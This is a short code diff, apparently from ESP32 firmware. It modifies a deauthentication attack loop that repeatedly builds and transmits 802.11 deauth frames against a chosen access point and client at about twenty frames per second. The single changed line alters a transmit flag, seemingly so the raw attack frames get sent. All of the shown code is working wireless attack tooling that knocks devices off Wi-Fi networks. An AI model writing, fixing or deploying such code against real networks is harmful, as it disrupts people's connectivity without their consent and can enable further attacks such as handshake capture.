@@ -3728,7 +3728,7 @@ static void deauth_attack_task(void *arg) {
     int sent = 0;
     while (s_deauth_attack_on) {
         deauth_frame_build(frame, s_deauth_target_bssid, s_deauth_target_client);
-        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, true);
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_AP, frame, 26, false);
         if (e == ESP_OK) { sent++; s_deauth_attack_count++; s_deauth_last_err = 0; }
         else { s_deauth_last_err = (int)e; static int _log=0; if (_log++ < 5) ESP_LOGE("DEAUTH", "tx fail: %s", esp_err_to_name(e)); }
         vTaskDelay(pdMS_TO_TICKS(50));   /* 20 frames/sec */
